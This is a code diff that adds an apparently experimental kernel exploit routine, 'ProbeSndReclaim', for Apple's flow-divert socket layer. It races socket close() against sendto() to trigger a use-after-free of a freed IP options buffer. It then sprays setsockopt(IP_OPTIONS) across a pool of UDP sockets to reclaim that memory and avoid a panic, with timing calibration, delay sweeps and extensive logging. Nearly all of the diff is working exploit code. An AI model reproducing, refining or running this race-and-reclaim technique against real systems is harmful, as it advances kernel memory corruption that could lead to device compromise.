@@ -877,6 +877,18 @@ static atomic_int g_closer_errno;
 static atomic_uint_fast64_t g_c0_ns;
 static atomic_uint_fast64_t g_c1_ns;
 static atomic_int g_closer_stop;
+/* Optional post-close reclaim spray (ProbeSndReclaim): after close() returns,
+ * this same thread immediately calls setsockopt(IP_OPTIONS, 40 bytes) on a
+ * pool of pre-created UDP sockets. Each setsockopt does MGET(MT_HEADER) before
+ * freeing the old options, so the first MGET on this CPU should pop the just
+ * freed inp_options mbuf from the per-CPU mcache. */
+#define SND_POOL_N 16
+static int g_pool_fds[SND_POOL_N];
+static atomic_int g_pool_n;
+static atomic_int g_spray_mode;
+static uint8_t g_spray_opts[40];
+static atomic_int g_spray_ok;
+static atomic_uint_fast64_t g_c2_ns;
 
 static void *snd_closer_thread(void *arg) {
     (void)arg;
@@ -906,6 +918,20 @@ static void *snd_closer_thread(void *arg) {
         int e = (r == 0) ? 0 : errno;
         atomic_store_explicit(&g_closer_errno, e, memory_order_relaxed);
         atomic_store_explicit(&g_c1_ns, snd_now_ns(), memory_order_relaxed);
+        if (atomic_load_explicit(&g_spray_mode, memory_order_relaxed)) {
+            int n = atomic_load_explicit(&g_pool_n, memory_order_relaxed);
+            if (n > SND_POOL_N) n = SND_POOL_N;
+            int ok = 0;
+            for (int i = 0; i < n; i++) {
+                int pfd = g_pool_fds[i];
+                if (pfd >= 0 &&
+                    setsockopt(pfd, IPPROTO_IP, IP_OPTIONS, g_spray_opts, (socklen_t)sizeof g_spray_opts) == 0) {
+                    ok++;
+                }
+            }
+            atomic_store_explicit(&g_spray_ok, ok, memory_order_relaxed);
+            atomic_store_explicit(&g_c2_ns, snd_now_ns(), memory_order_relaxed);
+        }
         atomic_store_explicit(&g_closer_done, req, memory_order_release);
     }
 }
@@ -1344,4 +1370,339 @@ void ProbeSndUAF(void) {
     snd_write_last(@"snduaf: ipsecE done");
     close(kfd);
     [[ProbeLog shared] log:@"snduaf: end"];
+}
+
+// ---------------------------------------------------------------------------
+// ProbeSndReclaim: inp_options UAF "safe reclaim" timing test.
+// Same dangerous race as the original snduaf opt-UAF (race socket HAS
+// IP_OPTIONS), but the closer thread, immediately after close(fd) returns,
+// does setsockopt(IP_OPTIONS, 40B) on a pool of pre-created UDP sockets on the
+// same CPU. If the freed options mbuf is reclaimed before provider's
+// ip_output_list reads it, the bounds trap is avoided (no panic) and the race
+// keeps running; if reclaim loses the scheduling race, the old panic occurs.
+// ---------------------------------------------------------------------------
+void ProbeSndReclaim(void) {
+    [[ProbeLog shared] log:@"snduafR: start"];
+    snd_write_last(@"snduafR: begin");
+
+    int ie = 0;
+    uint32_t fd_id = snd_resolve("com.apple.flow-divert", &ie);
+    [[ProbeLog shared] log:@"snduafR: resolve flow-divert id=%u errno=%d", fd_id, ie];
+    if (!fd_id) return;
+
+    uint32_t kunit = 0;
+    int ce = 0;
+    int kfd = snd_connect_unit(fd_id, SND_FD_SENTINEL, &kunit, &ce);
+    [[ProbeLog shared] log:@"snduafR: kctl connect sentinel -> %s fd=%d unit=%u errno=%d(%s)",
+        kfd >= 0 ? "OK" : "FAIL", kfd, kunit, ce, strerror(ce)];
+    if (kfd < 0) return;
+    snd_send_group_init(kfd, "init");
+
+    struct sockaddr_in dst;
+    memset(&dst, 0, sizeof dst);
+    dst.sin_len = sizeof dst;
+    dst.sin_family = AF_INET;
+    dst.sin_port = htons(SND_DEFAULT_PORT);
+    dst.sin_addr.s_addr = inet_addr(SND_TEST_DEST);
+    g_snd_ifindex = snd_find_ifindex(&dst, g_snd_ifname, sizeof g_snd_ifname);
+    [[ProbeLog shared] log:@"snduafR: route ifindex=%d name=\"%s\"", g_snd_ifindex, g_snd_ifname];
+
+    // Find a reactive out-of-process flow-divert group (unit 1..30).
+    uint32_t reactive_unit = 0;
+    static uint8_t cpay[2048];
+    memset(cpay, 0x43, sizeof cpay);
+    for (uint32_t unit = 1; unit < 31 && reactive_unit == 0; unit++) {
+        int su = snd_make_udp(&dst, 0, 1, NULL, NULL);
+        if (su < 0) break;
+        uint8_t tok[64];
+        size_t tl = 0;
+        uint32_t zero = 0;
+        tl += snd_put_tlv(tok + tl, SND_TLV_CTL_UNIT, &zero, 4);
+        uint32_t aggb = htonl(1u << (unit - 1));
+        tl += snd_put_tlv(tok + tl, 26, &aggb, 4);
+        if (setsockopt(su, SOL_SOCKET, SND_SO_FLOW_DIVERT_TOKEN, tok, (socklen_t)tl) != 0) {
+            close(su);
+            continue;
+        }
+        errno = 0;
+        ssize_t cs = sendto(su, cpay, 1024, 0, (struct sockaddr *)&dst, sizeof dst);
+        if (cs != 1024) { close(su); continue; }
+        usleep(80000);
+        int soerr = -1;
+        socklen_t sl = sizeof soerr;
+        (void)getsockopt(su, SOL_SOCKET, SO_ERROR, &soerr, &sl);
+        uint8_t tb[160];
+        socklen_t tgl = sizeof tb;
+        errno = 0;
+        int tgr = getsockopt(su, SOL_SOCKET, SND_SO_FLOW_DIVERT_TOKEN, tb, &tgl);
+        errno = 0;
+        ssize_t v = sendto(su, cpay, 5, 0, (struct sockaddr *)&dst, sizeof dst);
+        if (tgr != 0 && v == 5) reactive_unit = unit;
+        close(su);
+    }
+    [[ProbeLog shared] log:@"snduafR: reactive_unit=%u", reactive_unit];
+    if (reactive_unit == 0) {
+        [[ProbeLog shared] log:@"snduafR: no reactive unit, stop"];
+        snd_write_last(@"snduafR: no reactive unit");
+        close(kfd);
+        return;
+    }
+
+    // Calibration: time from tsig to SO_FLOW_DIVERT_TOKEN cleared (approx unlock).
+    static uint8_t rpay[2048];
+    memset(rpay, 0x41, sizeof rpay);
+    uint64_t flip_min = ~0ull, flip_max = 0, flip_sum = 0;
+    int flip_n = 0;
+    for (int i = 0; i < 16; i++) {
+        int u = snd_make_udp(&dst, 1, 1, NULL, NULL);
+        if (u < 0) break;
+        uint8_t tok[64];
+        size_t tl = 0;
+        uint32_t zero = 0;
+        tl += snd_put_tlv(tok + tl, SND_TLV_CTL_UNIT, &zero, 4);
+        uint32_t aggb = htonl(1u << (reactive_unit - 1));
+        tl += snd_put_tlv(tok + tl, 26, &aggb, 4);
+        if (setsockopt(u, SOL_SOCKET, SND_SO_FLOW_DIVERT_TOKEN, tok, (socklen_t)tl) != 0) {
+            close(u);
+            continue;
+        }
+        uint64_t ts = snd_now_ns();
+        ssize_t s1 = sendto(u, rpay, 1024, 0, (struct sockaddr *)&dst, sizeof dst);
+        ssize_t s2 = (s1 == 1024) ? sendto(u, rpay, 1024, 0, (struct sockaddr *)&dst, sizeof dst) : -1;
+        uint64_t te = snd_now_ns();
+        if (s1 != 1024 || s2 != 1024) {
+            close(u);
+            continue;
+        }
+        uint64_t flip_t = 0;
+        for (;;) {
+            uint8_t tb[160];
+            socklen_t tgl = sizeof tb;
+            errno = 0;
+            int r = getsockopt(u, SOL_SOCKET, SND_SO_FLOW_DIVERT_TOKEN, tb, &tgl);
+            if (r != 0) { flip_t = snd_now_ns(); break; }
+            if (snd_now_ns() - te > 3000000ull) break;
+            for (int z = 0; z < 200; z++) snd_pause();
+        }
+        if (flip_t) {
+            uint64_t f_us = (flip_t - ts) / 1000;
+            if (f_us < flip_min) flip_min = f_us;
+            if (f_us > flip_max) flip_max = f_us;
+            flip_sum += f_us;
+            flip_n++;
+            if (i < 12) {
+                [[ProbeLog shared] log:@"snduafR: calib %d sendto_ret_us=%llu flip_from_sig_us=%llu",
+                    i, (unsigned long long)((te - ts) / 1000), (unsigned long long)f_us];
+            }
+        } else {
+            [[ProbeLog shared] log:@"snduafR: calib %d no flip within 3ms", i];
+        }
+        close(u);
+        usleep(2000);
+    }
+    [[ProbeLog shared] log:@"snduafR: calib n=%d min_us=%llu max_us=%llu avg_us=%llu", flip_n,
+        (unsigned long long)(flip_n ? flip_min : 0), (unsigned long long)flip_max,
+        (unsigned long long)(flip_n ? flip_sum / (uint64_t)flip_n : 0)];
+
+    // Pre-create reclaim pool sockets (IP_OPTIONS is applied by closer only).
+    memset(g_spray_opts, 1, sizeof g_spray_opts); /* NOP,NOP,... */
+    g_spray_opts[sizeof(g_spray_opts) - 1] = 0;   /* ...,EOL: valid 40B IP options */
+    int pool_ok = 0;
+    for (int i = 0; i < SND_POOL_N; i++) {
+        g_pool_fds[i] = socket(AF_INET, SOCK_DGRAM, 0);
+        if (g_pool_fds[i] >= 0) pool_ok++;
+    }
+    atomic_store(&g_pool_n, SND_POOL_N);
+    atomic_store(&g_spray_mode, 1);
+    atomic_store(&g_spray_ok, 0);
+    atomic_store(&g_c2_ns, 0);
+    [[ProbeLog shared] log:@"snduafR: pool sockets ok=%d/%d", pool_ok, SND_POOL_N];
+    if (pool_ok == 0) {
+        close(kfd);
+        return;
+    }
+
+    atomic_store(&g_closer_req, 0);
+    atomic_store(&g_closer_done, 0);
+    atomic_store(&g_closer_stop, 0);
+    pthread_t cth;
+    if (pthread_create(&cth, NULL, snd_closer_thread, NULL) != 0) {
+        [[ProbeLog shared] log:@"snduafR: pthread_create closer failed"];
+        close(kfd);
+        return;
+    }
+
+    // Delay sweep like the original opt-UAF race: close should hit the socket
+    // unlock window (flip time) so close() detach runs before ip_output_list
+    // reads inp_options.
+    uint64_t lo_us = 0, hi_us = 2000;
+    if (flip_n) {
+        lo_us = (flip_min > 200) ? flip_min - 200 : 0;
+        hi_us = flip_max + 400;
+        if (hi_us < lo_us + 200) hi_us = lo_us + 200;
+    }
+    if (hi_us > 5000) hi_us = 5000;
+    int nb = (int)((hi_us - lo_us) / 10);
+    if (nb < 8) nb = 8;
+    if (nb > SND_NBUCKET2) nb = SND_NBUCKET2;
+    uint64_t step_us = (hi_us - lo_us + (uint64_t)nb - 1) / (uint64_t)nb;
+    if (step_us < 1) step_us = 1;
+    [[ProbeLog shared] log:@"snduafR: race start range=[%llu..%llu]us nb=%d step=%lluus reactive_unit=%u pool=%d",
+        (unsigned long long)lo_us, (unsigned long long)hi_us, nb, (unsigned long long)step_us,
+        reactive_unit, SND_POOL_N];
+    snd_write_last(@"snduafR: race start");
+
+    struct snd_bstat bs[SND_NBUCKET2];
+    memset(bs, 0, sizeof bs);
+    uint64_t rounds = 0, token_fail = 0, send_fail = 0, close_err = 0, inside = 0, stuck = 0;
+    uint64_t cb_all[5] = {0};
+    uint64_t spray_ok_sum = 0, spray_us_sum = 0, spray_n = 0, spray_zero = 0;
+    double t_start = snd_now_s();
+    double t_end = t_start + SND_MAX_SECS;
+    double t_last_log = t_start;
+    int seq = 0;
+    uint64_t tfail_logged = 0, detail_logs = 0;
+
+    while (snd_now_s() < t_end) {
+        int u = snd_make_udp(&dst, 1, 1, NULL, NULL);
+        if (u < 0) { token_fail++; continue; }
+        uint8_t tok[64];
+        size_t tl = 0;
+        uint32_t zero = 0;
+        tl += snd_put_tlv(tok + tl, SND_TLV_CTL_UNIT, &zero, 4);
+        uint32_t aggb = htonl(1u << (reactive_unit - 1));
+        tl += snd_put_tlv(tok + tl, 26, &aggb, 4);
+        errno = 0;
+        int tr = setsockopt(u, SOL_SOCKET, SND_SO_FLOW_DIVERT_TOKEN, tok, (socklen_t)tl);
+        int te = errno;
+        if (tr != 0) {
+            token_fail++;
+            if (tfail_logged < 8) {
+                tfail_logged++;
+                [[ProbeLog shared] log:@"snduafR: token FAIL ret=%d errno=%d(%s) round=%llu",
+                    tr, te, strerror(te), rounds];
+            }
+            close(u);
+            if (token_fail > 2000) break;
+            continue;
+        }
+
+        int b = (int)(rounds % (uint64_t)nb);
+        uint64_t jit = (uint64_t)(rand() % (int)(step_us * 1000));
+        uint64_t delay_ns = (lo_us + (uint64_t)b * step_us) * 1000 + jit;
+        if (delay_ns > hi_us * 1000) delay_ns = hi_us * 1000;
+        int bidx = (int)((delay_ns / 1000 - lo_us) / step_us);
+        if (bidx < 0) bidx = 0;
+        if (bidx >= nb) bidx = nb - 1;
+
+        atomic_store_explicit(&g_closer_fd, u, memory_order_relaxed);
+        atomic_store_explicit(&g_closer_delay_ns, delay_ns, memory_order_relaxed);
+        uint64_t tsig = snd_now_ns();
+        atomic_store_explicit(&g_sig_ns, tsig, memory_order_relaxed);
+        int myseq = ++seq;
+        atomic_store_explicit(&g_closer_req, myseq, memory_order_release);
+
+        errno = 0;
+        ssize_t s1 = sendto(u, rpay, 1024, 0, (struct sockaddr *)&dst, sizeof dst);
+        ssize_t s2 = (s1 == 1024) ? sendto(u, rpay, 1024, 0, (struct sockaddr *)&dst, sizeof dst) : -1;
+        uint64_t tret = snd_now_ns();
+        if (s1 != 1024 || s2 != 1024) send_fail++;
+
+        uint64_t w0 = snd_now_ns();
+        int done;
+        for (;;) {
+            done = atomic_load_explicit(&g_closer_done, memory_order_acquire);
+            if (done == myseq) break;
+            if (snd_now_ns() - w0 > 60000000ull) break;
+            snd_pause();
+        }
+        if (done != myseq) {
+            stuck++;
+            [[ProbeLog shared] log:@"snduafR: closer STUCK seq=%d round=%llu fd=%d delay=%lluns",
+                myseq, rounds, u, (unsigned long long)delay_ns];
+            break;
+        }
+        uint64_t tc0 = atomic_load_explicit(&g_c0_ns, memory_order_relaxed);
+        uint64_t tc1 = atomic_load_explicit(&g_c1_ns, memory_order_relaxed);
+        uint64_t tc2 = atomic_load_explicit(&g_c2_ns, memory_order_relaxed);
+        int cerr = atomic_load_explicit(&g_closer_errno, memory_order_relaxed);
+        int sok = atomic_load_explicit(&g_spray_ok, memory_order_relaxed);
+
+        double send_us = (double)(tret - tsig) / 1000.0;
+        double close_us = (double)(tc1 - tc0) / 1000.0;
+        double spray_us = (tc2 >= tc1) ? (double)(tc2 - tc1) / 1000.0 : 0.0;
+        int is_inside = (tc1 <= tret);
+        if (is_inside) inside++;
+        if (cerr != 0) {
+            close_err++;
+            if (close_err <= 8) {
+                [[ProbeLog shared] log:@"snduafR: close errno=%d(%s) round=%llu fd=%d",
+                    cerr, strerror(cerr), rounds, u];
+            }
+            close(u);
+        }
+        struct snd_bstat *st = &bs[bidx];
+        st->n++;
+        if (is_inside) st->inside++;
+        if (s1 != 1024 || s2 != 1024) st->send_err++;
+        if (cerr != 0) st->close_err++;
+        st->cb[snd_cbucket(close_us)]++;
+        st->sum_send_us += (uint64_t)send_us;
+        st->sum_close_us += (uint64_t)close_us;
+        cb_all[snd_cbucket(close_us)]++;
+        spray_ok_sum += (uint64_t)(sok > 0 ? sok : 0);
+        spray_us_sum += (uint64_t)spray_us;
+        spray_n++;
+        if (sok <= 0) spray_zero++;
+
+        if (detail_logs < 32) {
+            detail_logs++;
+            [[ProbeLog shared] log:@"snduafR: r=%llu delay=%.1fus send=%.1fus cstart=%+.1f cend=%+.1f close=%.1fus spray=%.1fus sok=%d",
+                rounds, (double)delay_ns / 1000.0, send_us,
+                ((double)tc0 - (double)tsig) / 1000.0, ((double)tc1 - (double)tsig) / 1000.0,
+                close_us, spray_us, sok];
+        }
+
+        rounds++;
+        double tn = snd_now_s();
+        if (tn - t_last_log >= 1.0) {
+            t_last_log = tn;
+            [[ProbeLog shared] log:@"snduafR: t=%.0fs rounds=%llu tfail=%llu sfail=%llu cerr=%llu inside=%llu spray_avg=%.1f spray_zero=%llu | close_us <10:%llu 10-30:%llu 30-100:%llu 100-300:%llu >=300:%llu",
+                tn - t_start, rounds, token_fail, send_fail, close_err, inside,
+                spray_n ? (double)spray_ok_sum / (double)spray_n : 0.0, spray_zero,
+                cb_all[0], cb_all[1], cb_all[2], cb_all[3], cb_all[4]];
+            snd_write_last([NSString stringWithFormat:@"snduafR: t=%.0fs rounds=%llu inside=%llu sprayn=%llu spray_zero=%llu",
+                tn - t_start, rounds, inside, spray_n, spray_zero]);
+        }
+        // Give the provider time to finish ip_output_list before the pool
+        // sockets' options get replaced/freed in the next round.
+        usleep(300);
+    }
+
+    atomic_store(&g_spray_mode, 0);
+    atomic_store(&g_closer_stop, 1);
+    atomic_fetch_add(&g_closer_req, 1);
+    pthread_join(cth, NULL);
+
+    [[ProbeLog shared] log:@"snduafR: done rounds=%llu tfail=%llu sfail=%llu cerr=%llu inside=%llu stuck=%llu spray_avg=%.1f spray_zero=%llu",
+        rounds, token_fail, send_fail, close_err, inside, stuck,
+        spray_n ? (double)spray_ok_sum / (double)spray_n : 0.0, spray_zero];
+    for (int i = 0; i < nb; i++) {
+        struct snd_bstat *st = &bs[i];
+        if (!st->n) continue;
+        [[ProbeLog shared] log:@"snduafR: bucketR %d delay~%llu-%lluus n=%llu inside=%llu sfail=%llu cerr=%llu close_us <10:%llu 10-30:%llu 30-100:%llu 100-300:%llu >=300:%llu avg_send=%.1f avg_close=%.1f",
+            i, (unsigned long long)(lo_us + (uint64_t)i * step_us),
+            (unsigned long long)(lo_us + (uint64_t)(i + 1) * step_us),
+            st->n, st->inside, st->send_err, st->close_err,
+            st->cb[0], st->cb[1], st->cb[2], st->cb[3], st->cb[4],
+            st->n ? (double)st->sum_send_us / (double)st->n : 0.0,
+            st->n ? (double)st->sum_close_us / (double)st->n : 0.0];
+    }
+
+    for (int i = 0; i < SND_POOL_N; i++) {
+        if (g_pool_fds[i] >= 0) close(g_pool_fds[i]);
+    }
+    snd_write_last(@"snduafR: done");
+    close(kfd);
+    [[ProbeLog shared] log:@"snduafR: end"];
 }
